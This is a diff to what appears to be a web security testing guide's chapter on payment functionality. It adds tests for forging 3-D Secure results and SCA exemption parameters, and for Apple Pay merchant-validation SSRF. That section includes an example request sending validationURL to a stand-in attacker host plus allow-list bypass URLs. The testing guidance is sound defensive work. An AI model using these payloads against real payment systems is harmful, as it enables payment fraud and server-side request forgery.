@@ -147,7 +147,7 @@ Once you have this key, you can then try and create an encrypted request (based 
 
 #### Secure Hashes
 
-Other payment gateways use a secure hash (or a HMAC) of the transaction details to prevent tampering. The exact details of how this is done will vary between providers (for example, [Adyen](https://docs.adyen.com/online-payments/classic-integrations/hosted-payment-pages/hmac-signature-calculation) uses HMAC-SHA256), but it will normally include the details of the transaction and a secret value. For example, a hash may be calculated as:
+Other payment gateways use a secure hash (or a HMAC) of the transaction details to prevent tampering. The exact details of how this is done will vary between providers (for example, [Peach Payments](https://developer.peachpayments.com/docs/checkout-authentication) uses HMAC-SHA256), but it will normally include the details of the transaction and a secret value. For example, a hash may be calculated as:
 
 ```php
 $secure_hash = md5($merchant_id . $transaction_id . $items . $total_value . $secret)
@@ -189,6 +189,27 @@ Many card payments are protected with 3-D Secure and, in some regions, Strong Cu
 - Client-supplied parameters can request that authentication be skipped or reduced.
 - A failed or abandoned authentication challenge can be bypassed by switching payment method or retrying with the same basket.
 
+Some applications receive the 3-D Secure result themselves and forward it to the payment provider, instead of letting the provider run the whole flow. In that case, look for the following fields in requests that pass through the browser. The names vary between providers, and the [Adyen 3D Secure 2 API reference](https://docs.adyen.com/online-payments/3d-secure/api-reference) shows how one provider maps them to the names in the EMVCo specification.
+
+| Field | Meaning |
+|-------|---------|
+| `transStatus` | Result of the authentication, such as `Y` (authenticated), `N` (not authenticated), `C` (challenge required) or `R` (rejected by the issuer) |
+| `authenticationValue` (often called `cavv` or `cryptogram`) | Cryptographic proof of the authentication |
+| `eci` | Electronic Commerce Indicator, a code for the authentication result that differs between card schemes |
+| `dsTransID` | Transaction identifier assigned by the card scheme's Directory Server |
+
+Change `transStatus` from `N` to `Y`, and replace the other values with ones captured from an earlier successful payment. The order should not complete in either case.
+
+In the European Union, [Commission Delegated Regulation (EU) 2018/389](https://eur-lex.europa.eu/eli/reg_del/2018/389/oj/eng) defines the SCA rules. Article 5 requires the authentication code to be specific to the amount and the payee, so a change to either one must invalidate it. The regulation also allows payment service providers to skip SCA for some payments, including:
+
+- Payments to a payee on the payer's list of trusted beneficiaries (Article 13).
+- Later payments in a recurring series with the same amount and payee (Article 14).
+- Remote payments of up to EUR 30, subject to limits on the total amount or number of payments since SCA was last applied (Article 16).
+- Corporate payments made through dedicated processes that are not available to consumers (Article 17).
+- Remote payments that the payment service provider identifies as low risk (Article 18).
+
+The browser should not be able to choose an exemption. Look for parameters that request one, such as `scaExemption` or `threeDSRequestorChallengeInd` in Adyen integrations, and test whether adding or changing them affects whether a challenge is shown. A missing challenge is not a vulnerability by itself, because the provider or the issuer may have applied a valid exemption.
+
 ### Digital Wallets
 
 Wallets such as Google Pay and Apple Pay return a payment token to the website, which the application passes to its back end and on to the payment service provider (see the [Google Pay web overview](https://developers.google.com/pay/api/web/overview)). Test whether the application:
@@ -198,6 +219,24 @@ Wallets such as Google Pay and Apple Pay return a payment token to the website, 
 - Treats a client-side "payment succeeded" event as proof of payment, rather than waiting for confirmation from the payment provider.
 
 Wallet flows often bypass the application's own card entry form and its validation, so the price, currency and quantity tests described above should be repeated through this path.
+
+#### Apple Pay Merchant Validation
+
+When the Apple Pay payment sheet opens on a website, the merchant's server must request a session from Apple before the payment can continue. In the Apple Pay JS API, the browser receives a `validationURL` and passes it to the server, which [sends a request to that URL](https://developer.apple.com/documentation/applepayontheweb/requesting-an-apple-pay-payment-session) using its merchant identity certificate. If the server does not restrict the URL, this is a [Server-Side Request Forgery](../11-Injection/23-Server-Side_Request_Forgery.md) vulnerability.
+
+To test this, start an Apple Pay payment, intercept the request that contains the validation URL, and replace it with a host that you control. The endpoint and parameter names are specific to each application. For example:
+
+```http
+POST /api/applepay/validate-merchant HTTP/1.1
+Host: www.example.com
+Content-Type: application/json
+
+{"validationURL":"https://attacker.example.net/paymentSession"}
+```
+
+The application is vulnerable if your host receives a request. Also check whether the response from your host is returned to the browser, as this may make it possible to read the content of internal services.
+
+If the server rejects the URL, test whether the check can be bypassed, for example with `https://apple-pay-gateway.apple.com.attacker.example.net/` or `https://apple-pay-gateway.apple.com@attacker.example.net/`. Apple publishes the [list of domains](https://developer.apple.com/documentation/applepayontheweb/setting-up-your-server) that the server needs to reach, and recommends a strict allow list.
 
 ### Discount Codes
 
@@ -416,6 +455,7 @@ A single unexpected response is not proof of a race. Repeat the burst several ti
 - [HTTP Parameter Pollution](../11-Injection/18-HTTP_Parameter_Pollution.md)
 - [SQL Injection](../11-Injection/01-SQL_Injection.md)
 - [Circumvention of Work Flows](06-Circumvention_of_Work_Flows.md)
+- [Server-Side Request Forgery](../11-Injection/23-Server-Side_Request_Forgery.md)
 - [Content Security Policy](../06-Configuration_and_Deployment_Management/10-Content_Security_Policy.md)
 - [Race Conditions](#race-conditions) (earlier in this document)
 
@@ -430,6 +470,8 @@ A single unexpected response is not proof of a race. Repeat the burst several ti
 - Ensure that application payment flow is robust and that steps can't be performed out of sequence.
 - Confirm the payment status with the payment provider server-to-server before fulfilling an order, and do not rely on browser redirects or client-side events.
 - Bind any 3-D Secure or wallet authentication result to the order, amount and currency it was issued for, and reject reuse.
+- Decide on the server whether to request an SCA exemption, and ignore any exemption values sent by the client.
+- Only send Apple Pay merchant validation requests to the domains published by Apple, using a strict allow list.
 - Verify the signature and timestamp of all payment provider webhooks, and process each event idempotently.
 - Where an embedded payment form is used, maintain an inventory of scripts on the payment page and protect them with a restrictive Content Security Policy and Subresource Integrity.
 - Prevent race conditions by making each check and the update that depends on it a single atomic operation:
@@ -451,6 +493,10 @@ A single unexpected response is not proof of a race. Repeat the burst several ti
 - [Payment Card Industry Data Security Standard (PCI DSS)](https://www.pcisecuritystandards.org/document_library/)
 - [PCI SSC FAQ 1588: SAQ A script requirements](https://www.pcisecuritystandards.org/faqs/1588)
 - [Google Pay API for the web: Overview](https://developers.google.com/pay/api/web/overview)
+- [Apple Pay on the Web: Requesting an Apple Pay payment session](https://developer.apple.com/documentation/applepayontheweb/requesting-an-apple-pay-payment-session)
+- [Apple Pay on the Web: Setting up your server](https://developer.apple.com/documentation/applepayontheweb/setting-up-your-server)
+- [Commission Delegated Regulation (EU) 2018/389 on strong customer authentication](https://eur-lex.europa.eu/eli/reg_del/2018/389/oj/eng)
+- [Adyen: 3D Secure 2 API reference](https://docs.adyen.com/online-payments/3d-secure/api-reference)
 - [Stripe: Receive Stripe events in your webhook endpoint](https://docs.stripe.com/webhooks)
 - [Visa Processing E-Commerce Payments guidance](https://web.archive.org/web/2023/https://www.visa.co.uk/dam/VCOM/regional/ve/unitedkingdom/PDF/risk/processing-e-commerce-payments-guide-73-17337.pdf)
 - [PortSwigger Research: Smashing the state machine: the true potential of web race conditions](https://portswigger.net/research/smashing-the-state-machine)
